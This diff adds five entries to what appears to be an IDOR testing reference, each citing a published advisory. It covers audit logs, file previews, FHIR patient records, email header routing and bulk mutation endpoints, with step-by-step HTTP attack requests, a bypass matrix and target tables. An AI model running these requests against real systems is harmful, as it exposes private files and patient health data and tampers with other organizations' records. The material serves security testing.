@@ -1288,6 +1288,40 @@ done
     CVE-2025-64706 (Typebot). Always check DELETE responses on token management endpoints for
     reflected credential values.
 
+26. **Audit log / activity event IDOR** (NEW 2026-06) — Audit trail endpoints implement
+    team-level isolation but skip per-event ownership checks. A read-only viewer supplies
+    another user's `actorId` or `documentId` to retrieve their full private event history,
+    including document titles and change records. Confirmed in Outline (GHSA-h9mv-vg9r-8c7c).
+    Always test: can you access events for users whose data you cannot directly view?
+
+27. **File preview / thumbnail endpoint IDOR** (NEW 2026-06) — Preview and thumbnail
+    generation endpoints (`/core/preview?fileId=`, `/thumbnail?file_id=`) apply no ownership
+    check on the `fileId` parameter. Any authenticated user enumerates sequential file IDs to
+    preview unshared private files. Confirmed in Nextcloud CVE-2025-64011. CDN/media proxy
+    variants exist where the pre-fetch layer serves cached content without re-validating auth.
+
+28. **FHIR patient compartment bypass** (NEW 2026-06) — FHIR resource types that omit the
+    patient compartment filtering interface allow patient-scoped OAuth2 tokens to access PHI
+    for all patients system-wide. Scope enforcement fires only when the service implements the
+    required interface; missing it is silent. Confirmed in OpenEMR CVE-2026-24487 (CareTeam
+    resource, CVSS High). Test every FHIR resource type with a patient-scoped token and no
+    `?patient=` filter — any response is a breach.
+
+29. **Inbound email header routing IDOR** (NEW 2026-06) — Platforms that route inbound emails
+    to internal objects (agents, tickets, threads) parse the `Message-ID` / `References`
+    headers to find the target. With no cryptographic verification of these headers, an
+    attacker crafts them to route mail to any internal object. Confirmed in Cloudflare Agents
+    SDK CVE-2026-1664 (all < 0.3.7, CWE-639). Any support system advertising "reply to this
+    email to respond" is a candidate — extract ticket ID format from legitimate reply headers,
+    substitute foreign ticket ID.
+
+30. **Cross-workspace bulk mutation IDOR** (NEW 2026-06) — Bulk/batch endpoints validate
+    project membership in the URL but apply the mutation using an unfiltered `id__in=` query
+    against the entire instance. Any authenticated user includes foreign object UUIDs in the
+    bulk payload and silently tampers cross-organization data. Confirmed in Plane CVE-2026-39374.
+    Test all bulk-archive, bulk-delete, bulk-assign, and bulk-status-update endpoints with
+    foreign workspace UUIDs in the payload.
+
 ---
 
 ## Bypass Matrix
@@ -1335,6 +1369,11 @@ done
 | Path-based regex ACL | Inject URL-encoded slash `%2F..%2F`, Unicode solidus `／`, or null byte `%00` into ID field — ACL regex bypassed, router normalizes path |
 | Token deletion response | Send DELETE on another user's API token — response echoes plaintext credential value (CVE-2025-64706) |
 | OData resource authorization | Use `$expand` to traverse to related entities owned by other users; use `$filter` cross-tenant to enumerate records |
+| Audit log scoped to team | Supply another user's `actorId` / `documentId` — team check passes, per-event ownership never verified |
+| File preview requires ownership | Enumerate sequential `fileId` on `/preview` or `/thumbnail` endpoint — ownership check applied to download, not rendering |
+| FHIR patient compartment scope | Omit `?patient=` filter entirely with patient-scoped token — resource type missing compartment interface returns all patients' PHI |
+| Email routing authentication | Craft `Message-ID` / `References` headers with victim's object ID — email routed to arbitrary internal agent/ticket without validation |
+| Bulk endpoint project auth | Include foreign workspace UUID in bulk payload array alongside your own — project-URL auth fires, but `id__in=` query lacks workspace boundary |
 
 ---
 
@@ -1382,6 +1421,11 @@ done
 | Token management endpoints (`DELETE /api/users/{id}/api-tokens/{id}`) | Integer / UUID | Delete victim's tokens + receive plaintext credential in response (CVE-2025-64706) |
 | Multi-auth-collection preferences/settings (platforms with multiple user types) | Sequential integer | Cross-collection ID collision: admin id=5 accesses customer id=5's data |
 | Any endpoint with `organizationId`/`workspaceId`/`tenantId` in request BODY (not URL) | UUID | Split-trust: URL param validated, body param unchecked → cross-org action |
+| Audit log / events API (`/api/events.list`, `/api/audit_logs`, `/api/activity`) | Numeric / GUID (`actorId`, `documentId`) | Full change history, document titles, admin activity — read-only users can spy on admins |
+| File preview / thumbnail endpoints (`/core/preview`, `/thumbnail`, `/api/media/{id}/render`) | Sequential integer (`fileId`, `mediaId`) | Access unshared private files — images, PDFs, spreadsheets — without file download auth |
+| FHIR resource endpoints (`/fhir/CareTeam`, `/fhir/Observation`, `/fhir/DocumentReference`) | UUID (patient ID + resource type) | PHI for all patients system-wide with any patient-scoped token; highest per-record sensitivity |
+| Inbound email routing endpoints (reply-to addresses, `POST /api/email/inbound`) | Email header values (`Message-ID`, `References`) | Route attacker email into victim's agent/ticket session → content injection or state hijack |
+| Bulk mutation endpoints (`/bulk-archive`, `/issue-dates/`, `/bulk-assign`, batch status-change) | UUID array in JSON body | Cross-workspace data tampering in single request; project-URL auth satisfied by attacker's own project |
 
 ---
 
@@ -2765,3 +2809,259 @@ GET /api/orders?filter[user_id][gte]=1&filter[user_id][lte]=9999
 # created_by, updated_by, tenant_id, org_id, company_id, account_id
 ```
 **Source:** https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control; https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Direct%20Object%20References
+
+---
+
+## IDOR in Audit Log / Activity Event Endpoints
+**Reference type:** Numeric / GUID (`actorId`, `documentId`, `eventId`)
+**API pattern:** REST
+**Authorization flaw:** Audit log and activity event APIs implement team-level or collection-level authorization — verifying the caller belongs to the right team — but skip individual event ownership validation. A low-privilege user (read-only viewer) can supply another user's `actorId` or `documentId` to retrieve their private event history. The server confirms team membership, not "does this actor ID belong to your session?"
+**Escalation:** Horizontal
+**Business impact:** Exposure of another user's full audit trail: document titles, access timestamps, action records, and sensitive change history not intended for the querying user. Enables reconnaissance of privileged users' activities or exfiltration of confidential document names via their change events.
+**Test payload:**
+```http
+# Step 1: Retrieve your own events to confirm the API works:
+POST /api/events.list HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{"actorId": "YOUR_USER_ID"}
+→ Returns your own audit events
+
+# Step 2: Enumerate another user's actorId (often leaked via /api/users.list):
+POST /api/users.list HTTP/1.1
+Authorization: Bearer <your-token>
+→ {"users": [{"id": "USER_ID_9982", "name": "Alice Admin", "role": "admin"}, ...]}
+
+# Step 3: Fetch victim's audit events (team-level auth passes, event-level auth missing):
+POST /api/events.list HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{"actorId": "USER_ID_9982"}
+→ Returns admin's full activity history: document names, changes, access times
+
+# Step 4: Substitute documentId to get all events on a specific document:
+POST /api/events.list HTTP/1.1
+Authorization: Bearer <your-token>
+{"documentId": "DOC_UUID_9982"}   ← another user's private document
+→ Returns full change log including confidential document title and editor history
+
+# Common audit log endpoint patterns:
+GET /api/audit_logs?actor_id=9982
+GET /api/activity?user_id=9982
+POST /api/events.list {"actorId": "...", "documentId": "..."}
+GET /api/users/9982/activity
+GET /api/timeline?userId=9982
+GET /api/logs?filter[actor]=9982
+
+# Burp tip: look for eventType, eventId, actorId, subjectId, resourceId in log requests
+# Always test: can you access events for users you cannot directly view?
+```
+**Source:** https://github.com/outline/outline/security/advisories/GHSA-h9mv-vg9r-8c7c
+
+---
+
+## IDOR in File Preview / Thumbnail Endpoint
+**Reference type:** Numeric (`fileId`, `mediaId`, `attachmentId`)
+**API pattern:** REST (media rendering / preview generation)
+**Authorization flaw:** File preview and thumbnail generation endpoints receive a `fileId` query parameter and serve a rendered representation (image, PDF preview, text snippet). Access control is enforced on the file download endpoint but not on the preview/thumbnail service, which is treated as a low-sensitivity helper endpoint. Any authenticated user can probe any `fileId` and receive a preview of files they do not own and were never shared with.
+**Escalation:** Horizontal
+**Business impact:** Unauthorized access to private, unshared files — documents, images, PDFs, spreadsheets — belonging to any other user by enumerating sequential or known file IDs. Particularly severe in cloud storage, document management, and note-taking apps where file contents can be fully reconstructed from previews.
+**Test payload:**
+```http
+# Step 1: Confirm your own file ID from normal app usage:
+GET /core/preview?fileId=402&x=250&y=250 HTTP/1.1
+Cookie: <your-session>
+→ 200 OK — renders preview of your own file
+
+# Step 2: Enumerate adjacent fileIds (often sequential):
+GET /core/preview?fileId=401&x=250&y=250 HTTP/1.1
+Cookie: <your-session>
+→ If 200 OK with another user's file → IDOR confirmed (CVE-2025-64011 Nextcloud pattern)
+
+GET /core/preview?fileId=400&x=250&y=250&mimeFallback=true HTTP/1.1
+
+# Also test with different resolution parameters:
+GET /thumbnail?file_id=401&size=large
+GET /api/media/401/preview
+GET /api/attachments/401/render?page=1
+GET /files/preview/401
+
+# Step 3: Mass enumerate using Burp Intruder:
+# Payload: fileId=§401§, range from your_id-500 to your_id+500
+# Filter: responses with Content-Type image/* or application/pdf → confirmed exposure
+
+# Variant — media proxy IDOR: internal CDN URL constructed from predictable fileId
+GET /cdn/files/401/thumbnail.jpg HTTP/1.1
+→ Serves unshared file bypassing S3 bucket policy (CDN node pre-fetches without re-auth)
+
+# Detection signals:
+# - Sequential integer fileIds or mediaIds in Burp history
+# - /preview, /thumbnail, /render, /view endpoints in JS source
+# - Content-Type image/* in responses from non-download paths
+```
+**Source:** https://gist.github.com/tarekramm/586dfe2d113fedfee6d71182570fc090 (CVE-2025-64011)
+
+---
+
+## IDOR in FHIR / Healthcare API Patient Compartment
+**Reference type:** UUID / resource ID (FHIR resource type)
+**API pattern:** REST (HL7 FHIR API, SMART on FHIR OAuth2-scoped)
+**Authorization flaw:** FHIR APIs issue patient-scoped OAuth2 tokens that are intended to grant access only to the authenticated patient's own records. Some FHIR resource types (CareTeam, Observation, DocumentReference) fail to implement the patient compartment filtering interface. When the resource service omits the patient UUID binding parameter, the scope enforcement logic never fires — any patient token accesses all patients' records of that resource type.
+**Escalation:** Horizontal (patient-scoped token → all-patients PHI)
+**Business impact:** Protected Health Information (PHI) exposure — care team compositions, provider assignments, patient-provider relationships, and clinical records system-wide — accessible with any patient's legitimate OAuth2 token. HIPAA breach potential across the entire EHR system. Confirmed in OpenEMR CVE-2026-24487 (CareTeam endpoint, CVSS High).
+**Test payload:**
+```http
+# Step 1: Obtain a patient-scoped SMART on FHIR token:
+POST /oauth/token HTTP/1.1
+{"grant_type": "authorization_code", "code": "<patient-auth-code>",
+ "scope": "patient/CareTeam.read patient/Patient.read"}
+→ {"access_token": "patient_token_XYZ", "patient": "patient-uuid-1001"}
+
+# Step 2: Query your own CareTeam (expected to work):
+GET /fhir/CareTeam?patient=patient-uuid-1001 HTTP/1.1
+Authorization: Bearer patient_token_XYZ
+→ Returns your own care team data
+
+# Step 3: Remove patient filter or substitute another patient's UUID:
+GET /fhir/CareTeam HTTP/1.1
+Authorization: Bearer patient_token_XYZ
+→ If returns ALL patients' care teams → compartment filter missing → IDOR confirmed
+
+GET /fhir/CareTeam?patient=patient-uuid-1002 HTTP/1.1
+Authorization: Bearer patient_token_XYZ
+→ Returns another patient's care team and provider assignments
+
+# Step 4: Test other FHIR resource types for same missing compartment filter:
+GET /fhir/Observation HTTP/1.1      ← lab results, vitals for all patients?
+GET /fhir/DocumentReference HTTP/1.1 ← clinical notes for all patients?
+GET /fhir/AllergyIntolerance HTTP/1.1
+GET /fhir/MedicationRequest HTTP/1.1
+GET /fhir/Appointment HTTP/1.1
+
+# SMART on FHIR scope substitution bypass:
+# If the token scope is validated but the resource filter is not enforced per-call:
+GET /fhir/Patient HTTP/1.1           ← all patients enumerated with patient-scoped token
+GET /fhir/Patient?_count=100 HTTP/1.1
+
+# Testing tools:
+# - HAPI FHIR testserver: https://hapi.fhir.org/baseR4
+# - inferno-community SMART on FHIR test suite
+# - Postman with FHIR + SMART on FHIR OAuth2 flow
+
+# Identification signals:
+# - /fhir/ URL prefix, OData-like query params (?_count, ?_format=json)
+# - x-api-version: R4 or FHIR version headers
+# - Response contains resourceType: "Bundle" with entry array
+```
+**Source:** https://github.com/openemr/openemr/security/advisories/GHSA-4frq-f657-hwrc (CVE-2026-24487)
+
+---
+
+## IDOR via Inbound Email Header Routing
+**Reference type:** Agent name / object instance ID (email headers)
+**API pattern:** REST / Email (inbound email-to-agent routing)
+**Authorization flaw:** Platforms that process inbound emails and route them to internal objects (agents, tickets, conversation threads, Durable Object instances) parse the `Message-ID` and `References` headers to determine the destination. These headers are fully attacker-controlled in any email the attacker sends. With no cryptographic validation or origin verification of the header values, an attacker can craft email headers to route the inbound message to an arbitrary internal object — including another user's agent or conversation thread — triggering actions, injecting content, or accessing state belonging to other users.
+**Escalation:** Horizontal / Vertical
+**Business impact:** Unauthorized access to or manipulation of any internal object reachable via email routing: AI agent sessions, support tickets, conversation threads, or Durable Object instances. Enables session hijacking, conversation injection, or triggering privileged actions in another user's context. Confirmed in Cloudflare Agents SDK CVE-2026-1664 (all versions < 0.3.7, CWE-639).
+**Test payload:**
+```
+# Context: a platform routes inbound emails to agents/objects via Message-ID/References headers
+
+# Normal email reply — routing uses References header to find the original conversation:
+From: attacker@evil.com
+To: platform-inbound@target.com
+Subject: Re: My support ticket
+References: <ticket-9001.abc123@platform.target.com>   ← legitimate ticket ID
+Message-ID: <attacker-reply.xyz@evil.com>
+[Body: normal reply]
+→ Routed to ticket 9001 — correct behavior
+
+# IDOR attack — craft References header to point to another user's object:
+From: attacker@evil.com
+To: platform-inbound@target.com
+Subject: Re: Something
+References: <ticket-9002.def456@platform.target.com>   ← victim's ticket ID
+Message-ID: <attacker-payload.abc@evil.com>
+[Body: injected content or trigger payload]
+→ Message routed to victim's ticket 9002 — no auth check on header value
+
+# Cloudflare Agents SDK specific (CVE-2026-1664):
+# createHeaderBasedEmailRouter() derives agentName and agentId from:
+#   Message-ID: <agentId.agentName@agents.domain>
+#   References: <agentId.agentName@agents.domain>
+# Craft to target another user's Durable Object:
+References: <VICTIM_AGENT_ID.VICTIM_AGENT_NAME@agents.target.com>
+# → Inbound email processed by victim's agent instance
+
+# Discovery steps:
+# 1. Intercept legitimate inbound email acknowledgment to extract ID format
+# 2. Enumerate agentId/ticketId from app UI, API responses, or error messages
+# 3. Send spoofed email with crafted References header to platform's inbound address
+# 4. Observe side effects: did the email appear in victim's inbox? Did it trigger an action?
+
+# High-value targets for email routing IDOR:
+# - Support ticket systems (Zendesk, Freshdesk, Intercom custom inbound handlers)
+# - AI agent platforms with email-to-agent capability
+# - CRM conversation threads with inbound email routing
+# - Any platform advertising "reply to this email to respond to your ticket"
+```
+**Source:** https://advisories.gitlab.com/pkg/npm/agents/CVE-2026-1664/; https://www.sentinelone.com/vulnerability-database/cve-2026-1664/
+
+---
+
+## Cross-Workspace Bulk Mutation IDOR
+**Reference type:** UUID (object ID in bulk update payload)
+**API pattern:** REST (bulk/batch mutation endpoint)
+**Authorization flaw:** Bulk update endpoints accept an array of object IDs and a shared mutation (date change, status update, tag assignment). The decorator validates that the caller is a member of the *project specified in the URL*, but the database query fetches all objects matching the supplied IDs without applying workspace or project boundary filters. Any authenticated user can include a foreign object's UUID in the bulk array and the mutation applies to it — silently crossing workspace and organization boundaries.
+**Escalation:** Horizontal / Tenant isolation
+**Business impact:** Cross-organization data tampering via bulk mutation — modify, corrupt, or disrupt issue timelines, dates, priorities, or statuses in any workspace across the entire instance. Enables sabotage of competitor timelines, schedule manipulation, or silent data corruption without direct read access. Confirmed in Plane CVE-2026-39374 (CVSS 6.5 Medium).
+**Test payload:**
+```http
+# Step 1: Observe your own bulk update request format:
+POST /api/workspaces/YOUR_SLUG/projects/YOUR_PROJECT_ID/issue-dates/ HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "updates": [
+    {"id": "YOUR_ISSUE_UUID", "start_date": "2026-07-01", "target_date": "2026-07-15"}
+  ]
+}
+→ 200 OK — your issue dates updated
+
+# Step 2: Insert a foreign issue UUID into the updates array:
+POST /api/workspaces/YOUR_SLUG/projects/YOUR_PROJECT_ID/issue-dates/ HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "updates": [
+    {"id": "VICTIM_ISSUE_UUID_FROM_ANOTHER_WORKSPACE",
+     "start_date": "2020-01-01", "target_date": "2020-01-02"}
+  ]
+}
+→ If 200 OK → victim's issue dates changed → cross-workspace IDOR confirmed
+
+# Step 3: Mix legitimate and foreign IDs in one bulk request:
+{
+  "updates": [
+    {"id": "YOUR_ISSUE_UUID",   "target_date": "2026-07-15"},
+    {"id": "VICTIM_ISSUE_UUID", "target_date": "2020-01-01"}   ← foreign org
+  ]
+}
+→ Server processes entire array; your issue updated correctly, victim's date sabotaged
+
+# General pattern — test ANY bulk/batch endpoint:
+POST /api/workspaces/<slug>/projects/<id>/bulk-archive   {"issue_ids": ["VICTIM_UUID"]}
+POST /api/workspaces/<slug>/projects/<id>/bulk-delete    {"ids": ["VICTIM_UUID"]}
+POST /api/workspaces/<slug>/projects/<id>/bulk-assign    {"ids": ["VICTIM_UUID"], "assignee": "attacker"}
+PATCH /api/items/bulk  {"items": [{"id": "VICTIM_UUID", "status": "cancelled"}]}
+
+# ID discovery for foreign objects:
+# - UUIDs often leaked in public changelogs, RSS feeds, embeds, webhook payloads
+# - If API supports /api/issues/search with open access → enumerate foreign UUIDs
+
+# Auth check pattern to audit in source code:
+# @allow_permission decorator fires → only checks project membership in URL
+# Issue.objects.filter(id__in=issue_ids) → no .filter(project=project) applied
+# The missing boundary filter is the vulnerability
+```
+**Source:** https://github.com/makeplane/plane/security/advisories/GHSA-4q54-h4x9-m329 (CVE-2026-39374)
